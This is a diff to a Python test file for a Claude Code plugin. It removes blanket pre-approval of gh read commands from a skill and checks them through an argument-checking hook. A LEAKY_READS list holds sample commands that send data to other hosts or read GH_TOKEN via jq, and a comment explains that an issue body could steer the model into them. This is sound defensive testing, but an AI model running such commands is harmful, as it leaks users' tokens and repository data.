@@ -10,6 +10,8 @@ from pathlib import Path
 
 PLUGIN = Path(__file__).resolve().parents[1]
 sys.path.insert(0, str(PLUGIN / "scripts"))
+sys.path.insert(0, str(PLUGIN / "hooks"))
+import approve
 import board
 import migrate
 
@@ -19,11 +21,43 @@ SCRIPT_RULE = re.compile(
     r"Bash\(python3 (\$\{CLAUDE_PLUGIN_ROOT\}/scripts/\w+\.py)( [^)]*)?\)"
 )
 BOARD_SKILLS = ["track", "init"]
-# The gh commands each board skill runs without a permission prompt. Each only reads.
+# The gh reads each board skill runs without a permission prompt: track's by the plugin's hook,
+# which checks their arguments, and init's one command by its allowed-tools.
 GH_READS = {
     "track": {"gh issue view", "gh issue list", "gh pr view", "gh pr list"},
     "init": {"gh repo view"},
 }
+INIT_REPO_VIEW = "gh repo view --json nameWithOwner --jq .nameWithOwner"
+
+
+# A gh read that sends what it names to another host, opens a browser at a URL that holds it, or
+# runs jq or a template, which read the environment, such as GH_TOKEN (#259).
+LEAKY_READS = [
+    "gh issue list -R 127.0.0.1:8080/secret/r",
+    "gh issue list -R example.invalid/o/r",
+    "gh issue view https://example.invalid/o/r/issues/1",
+    "gh pr list --web --search secret",
+    "gh pr view 1 -w",
+    "gh pr list --json number --jq env",
+    "gh issue list --json number --jq '$ENV.GH_TOKEN'",
+    "gh issue view 1 --json title --template '{{.title}}'",
+    "gh repo view example.invalid/o/r",
+    "gh repo view --web",
+    "gh repo view --json nameWithOwner --jq env",
+]
+
+
+def claude_code_approves(allowed, command):
+    """Whether a Bash rule in allowed-tools approves command, as Claude Code matches one:
+    Bash(PREFIX *) approves PREFIX alone or followed by a space and anything, and Bash(COMMAND)
+    approves only that command."""
+    for rule in re.findall(r"Bash\(([^)]*)\)", allowed):
+        if rule.endswith(" *"):
+            if command == rule[:-2] or command.startswith(rule[:-1]):
+                return True
+        elif command == rule:
+            return True
+    return False
 
 
 def skill(name):
@@ -69,6 +103,34 @@ class QuotedPathTest(unittest.TestCase):
                 self.assertTrue(rules)
                 for script, rest in rules:
                     self.assertIn(f"Bash(python3 '{script}'{rest})", allowed)
+
+
+class GhReadsTest(unittest.TestCase):
+    def test_no_skill_approves_a_gh_read_that_leaves_github_com_or_reads_the_environment(
+        self,
+    ):
+        # A skill's allowed-tools approve a command that matches them in the turn the skill was
+        # invoked in, whatever its arguments, and a hook that says nothing doesn't override them.
+        # Claude can load these skills on its own, so text it read, such as an issue body, could
+        # steer it to one of these in that turn (#259).
+        for name in SKILLS:
+            allowed = skill(name)[0]["allowed-tools"]
+            for command in LEAKY_READS:
+                with self.subTest(skill=name, command=command):
+                    self.assertFalse(claude_code_approves(allowed, command))
+
+    def test_claude_code_approves_as_the_rules_say(self):
+        allowed = "Bash(gh pr list *), Bash(gh repo view --json x)"
+        for command, approved in (
+            ("gh pr list", True),
+            ("gh pr list --state open", True),
+            ("gh pr listx", False),
+            ("gh repo view --json x", True),
+            ("gh repo view --json x --web", False),
+            ("gh repo view", False),
+        ):
+            with self.subTest(command=command):
+                self.assertEqual(claude_code_approves(allowed, command), approved)
 
 
 class BoardSkillsTest(unittest.TestCase):
@@ -119,16 +181,19 @@ class BoardSkillsTest(unittest.TestCase):
         # nothing, and an unapproved one stops the skill for a permission prompt all the same.
         for name, reads in GH_READS.items():
             with self.subTest(name):
-                front, body = skill(name)
-                approved = set(
-                    re.findall(r"Bash\((gh [a-z]+ [a-z]+) \*\)", front["allowed-tools"])
-                )
-                self.assertEqual(approved, reads)
-                for command in approved:
-                    self.assertIn(command.split()[2], {"view", "list"}, command)
+                _, body = skill(name)
                 named = set(re.findall(r"\bgh [a-z]+ [a-z]+", body))
                 named_reads = {c for c in named if c.split()[2] in {"view", "list"}}
-                self.assertEqual(named_reads, approved)
+                self.assertEqual(named_reads, reads)
+        # track's reads take any arguments, so the hook approves them once it has checked those,
+        # and its allowed-tools, which would approve them whatever they are, leave them out.
+        self.assertEqual(set(approve.READS), GH_READS["track"])
+        self.assertNotIn("gh ", skill("track")[0]["allowed-tools"])
+        # init runs one gh read, which its allowed-tools approve as it is written, and no other.
+        front, body = skill("init")
+        approved = re.findall(r"Bash\((gh [^)]*)\)", front["allowed-tools"])
+        self.assertEqual(approved, [INIT_REPO_VIEW])
+        self.assertEqual(re.findall(r"^gh repo view.*$", body, re.MULTILINE), approved)
 
 
 class TrackTest(unittest.TestCase):
@@ -138,24 +203,16 @@ class TrackTest(unittest.TestCase):
     def operations(self):
         return re.findall(r"(?:\[|\| )([a-z]+)", self.front["argument-hint"])
 
-    def test_it_pre_approves_board_py_and_gh_reads_only(self):
+    def test_it_pre_approves_board_py_only(self):
         # Claude loads track before every change, so approving gh issue create or gh label create
         # here would let it file issues and make labels in any repo. board.py file checks first
-        # that the repo is the user's, and refuses one that isn't, even with --not-mine.
+        # that the repo is the user's, and refuses one that isn't, even with --not-mine. Its gh
+        # reads go by the plugin's hook, which checks their arguments (#259).
         self.assertEqual(
             self.front["allowed-tools"].split(", "),
             [
                 "Bash(python3 ${CLAUDE_PLUGIN_ROOT}/scripts/board.py *)",
                 "Bash(python3 '${CLAUDE_PLUGIN_ROOT}/scripts/board.py' *)",
-            ]
-            + [
-                f"Bash({command} *)"
-                for command in [
-                    "gh issue view",
-                    "gh issue list",
-                    "gh pr view",
-                    "gh pr list",
-                ]
             ],
         )
 
@@ -256,11 +313,13 @@ class TrackTest(unittest.TestCase):
         self.assertIn(
             "after PRs merge, before you end a stretch of work", fields["description"]
         )
-        # Each list it runs is a gh read the skill pre-approves, from the latest update's time.
+        # Each list it runs is a gh read the hook approves, from the latest update's time.
         lists = re.findall(r"^gh .*$", section, re.MULTILINE)
         self.assertEqual(len(lists), 4)
         for command in lists:
             self.assertIn(" ".join(command.split()[:3]), GH_READS["track"], command)
+            at = command.replace("TIME", "2026-12-10T23:34:59Z")
+            self.assertTrue(approve.approves(at, approve.READS), command)
             self.assertRegex(
                 command, r'--search "(merged|created|closed):>TIME" --limit 1000'
             )
